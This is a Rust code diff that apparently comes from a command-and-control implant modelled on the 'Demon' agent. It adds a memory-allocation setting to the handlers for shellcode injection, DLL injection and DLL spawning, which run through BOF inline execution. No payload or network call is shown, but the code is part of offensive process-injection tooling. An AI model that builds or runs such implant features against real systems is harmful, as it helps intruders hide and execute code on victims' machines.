@@ -47,6 +47,7 @@ fn run_inject_bof(
     payload: &[u8],
     request_id: u32,
     command: DemonCommand,
+    memory_alloc: u32,
 ) -> DispatchResult {
     use super::chunk_bof::run_once;
 
@@ -61,7 +62,7 @@ fn run_inject_bof(
             return error_output_response(&format!("Injection: BOF asset unavailable: {message}"));
         }
     };
-    match run_once(&object, &args, request_id) {
+    match run_once(&object, &args, request_id, memory_alloc) {
         Ok(chunks) => DispatchResult::MultiRespond(
             chunks.into_iter().map(|chunk| Response::new(command, chunk)).collect(),
         ),
@@ -167,6 +168,7 @@ pub(super) fn handle_inject_shellcode(
             payload,
             request_id,
             DemonCommand::CommandInjectShellcode,
+            config.memory_alloc,
         )
     }
     #[cfg(not(windows))]
@@ -278,11 +280,21 @@ fn handle_inject_shellcode_native(payload: &[u8]) -> DispatchResult {
 /// `[technique: u32][pid: u32][loader: bytes][dll: bytes][params: bytes]`
 ///
 /// Outgoing payload (LE): `[status: u32]`
-pub(super) fn handle_inject_dll(payload: &[u8], request_id: u32) -> DispatchResult {
+pub(super) fn handle_inject_dll(
+    payload: &[u8],
+    request_id: u32,
+    memory_alloc: u32,
+) -> DispatchResult {
     // 只走内联执行：失败直接报错，不再回落原生实现。
     #[cfg(windows)]
     {
-        run_inject_bof(INJECT_SELECTOR_DLL, payload, request_id, DemonCommand::CommandInjectDll)
+        run_inject_bof(
+            INJECT_SELECTOR_DLL,
+            payload,
+            request_id,
+            DemonCommand::CommandInjectDll,
+            memory_alloc,
+        )
     }
     #[cfg(not(windows))]
     {
@@ -373,7 +385,11 @@ fn handle_inject_dll_native(payload: &[u8]) -> DispatchResult {
 /// Incoming payload (LE): `[loader: bytes][dll: bytes][args: bytes]`
 ///
 /// Outgoing payload (LE): `[status: u32]`
-pub(super) fn handle_spawn_dll(payload: &[u8], request_id: u32) -> DispatchResult {
+pub(super) fn handle_spawn_dll(
+    payload: &[u8],
+    request_id: u32,
+    memory_alloc: u32,
+) -> DispatchResult {
     // 只走内联执行：失败直接报错，不再回落原生实现。
     #[cfg(windows)]
     {
@@ -382,6 +398,7 @@ pub(super) fn handle_spawn_dll(payload: &[u8], request_id: u32) -> DispatchResul
             payload,
             request_id,
             DemonCommand::CommandSpawnDll,
+            memory_alloc,
         )
     }
     #[cfg(not(windows))]
